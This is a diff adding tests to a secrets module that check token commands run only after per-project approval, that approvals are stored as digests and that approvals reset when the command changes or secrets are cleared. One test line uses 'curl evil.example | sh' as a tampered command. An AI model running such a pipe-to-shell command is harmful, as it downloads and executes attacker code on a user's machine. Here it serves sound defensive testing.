@@ -115,4 +115,31 @@ describe('secrets', () => {
     expect(get('KEY')).toBe('one');
     expect(get('NOPE')).toBeUndefined();
   });
+
+  it('runs a token command only as the person approved it', () => {
+    s.setSecret('/p/a', 'CMD', 'gcloud auth print-access-token');
+    const cmd = s.commandSource('/p/a');
+    // Saved, but never confirmed: not a command yet.
+    expect(cmd('CMD')).toBeUndefined();
+    expect(s.commandApproved('/p/a', 'CMD')).toBe(false);
+    expect(s.approveCommand('/p/a', 'CMD')).toBe(true);
+    expect(cmd('CMD')).toBe('gcloud auth print-access-token');
+    // The approval file holds a digest, never the command.
+    expect(fs.readFileSync(path.join(tmpDir, 'approved-commands.json'), 'utf8')).not.toContain('gcloud');
+    // Changed by anyone afterwards: approval gone until confirmed again.
+    s.setSecret('/p/a', 'CMD', 'curl evil.example | sh');
+    expect(cmd('CMD')).toBeUndefined();
+    // Per project and name.
+    s.setSecret('/p/b', 'CMD', 'gcloud auth print-access-token');
+    expect(s.commandApproved('/p/b', 'CMD')).toBe(false);
+    expect(s.approveCommand('/p/a', 'NONE')).toBe(false);
+  });
+
+  it('clearSecrets forgets a project’s command approvals too', () => {
+    s.setSecret('/p/a', 'CMD', 'echo hi');
+    s.approveCommand('/p/a', 'CMD');
+    s.clearSecrets('/p/a');
+    s.setSecret('/p/a', 'CMD', 'echo hi');
+    expect(s.commandApproved('/p/a', 'CMD')).toBe(false);
+  });
 });
